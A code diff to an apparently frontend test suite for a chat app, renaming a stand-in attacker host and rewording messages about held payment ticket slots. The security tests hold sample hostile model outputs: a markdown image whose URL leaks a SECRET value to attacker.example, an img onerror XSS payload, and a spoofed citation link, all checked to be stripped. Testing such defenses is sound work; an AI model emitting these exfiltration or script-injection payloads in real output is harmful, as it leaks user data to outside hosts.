@@ -433,16 +433,16 @@ describe('a conversation', () => {
 
   it('loads no image the model writes, and shows its words', async () => {
     const text = await answered(
-      'Look: ![your spending](https://evil.example/p.png?d=SECRET) done',
+      'Look: ![your spending](https://attacker.example/p.png?d=SECRET) done',
     )
     expect(text.querySelector('img')).toBeNull()
     expect(text).toHaveTextContent('Look: your spending done')
-    expect(text.innerHTML).not.toContain('evil.example')
+    expect(text.innerHTML).not.toContain('attacker.example')
   })
 
   it('drops raw HTML, an image with a handler included', async () => {
     const text = await answered(
-      'Hi <img src=x onerror="alert(1)"> there\n\n<img src="https://evil.example/a.png">',
+      'Hi <img src=x onerror="alert(1)"> there\n\n<img src="https://attacker.example/a.png">',
     )
     expect(text.querySelector('img')).toBeNull()
     expect(text.innerHTML).not.toContain('onerror')
@@ -463,7 +463,7 @@ describe('a conversation', () => {
     // A link with a title is not one `numberSources` renumbers, so the
     // model's own URL reaches the page beside a real source's number.
     const text = await answered(
-      'Netflix went up[1](https://help.netflix.com/plans), says[¹](https://evil.example/x "Netflix"), and[²](https://other.example/y "t").',
+      'Netflix went up[1](https://help.netflix.com/plans), says[¹](https://attacker.example/x "Netflix"), and[²](https://other.example/y "t").',
       {
         citations: [
           { url: 'https://help.netflix.com/plans', title: 'Netflix plans' },
@@ -477,7 +477,7 @@ describe('a conversation', () => {
     for (const cite of cites) {
       expect(cite).toHaveAttribute('href', 'https://help.netflix.com/plans')
     }
-    expect(text.innerHTML).not.toContain('evil.example')
+    expect(text.innerHTML).not.toContain('attacker.example')
     // A number no source has is an ordinary link to where it says.
     const other = within(text as HTMLElement).getByRole('link', { name: '²' })
     expect(other).toHaveAttribute('href', 'https://other.example/y')
@@ -973,7 +973,7 @@ describe('held ticket slots', () => {
     freeAt,
   })
   const BOTH =
-    /^Questions are paused for nowEarlier answers were cut off before they could be paid for\. This app’s account can hold two at a time, and both are held /
+    /^Questions are paused for nowEarlier answers were cut off before they could be paid for\. This app’s account can hold 2 at a time, and both are held /
   const ONE =
     /^An earlier answer was cut off before it could be paid for, so answers will be slower /
 
@@ -994,19 +994,19 @@ describe('held ticket slots', () => {
     expect(screen.getByRole('button', { name: STARTERS[0] })).toBeDisabled()
   })
 
-  it('says up to an hour when the chain gave no time', async () => {
+  it('says until the tickets expire when the chain gave no time', async () => {
     setup({ readSlots: vi.fn(async () => reading(2, null)) })
     expect(
       await screen.findByText(/^Earlier answers were cut off/),
     ).toHaveTextContent(
-      'both are held for up to an hour. This clears by itself.',
+      'both are held until their tickets expire. This clears by itself.',
     )
   })
 
   it('one held is a quiet line, and Send still works', async () => {
     const { user } = setup({ readSlots: vi.fn(async () => reading(1, null)) })
     const line = await screen.findByText(ONE)
-    expect(line).toHaveTextContent(/slower for up to an hour\.$/)
+    expect(line).toHaveTextContent(/slower until its ticket expires\.$/)
     expect(screen.queryByText(/^Earlier answers were cut off/)).toBeNull()
     expect(await typed(user)).toBeEnabled()
   })
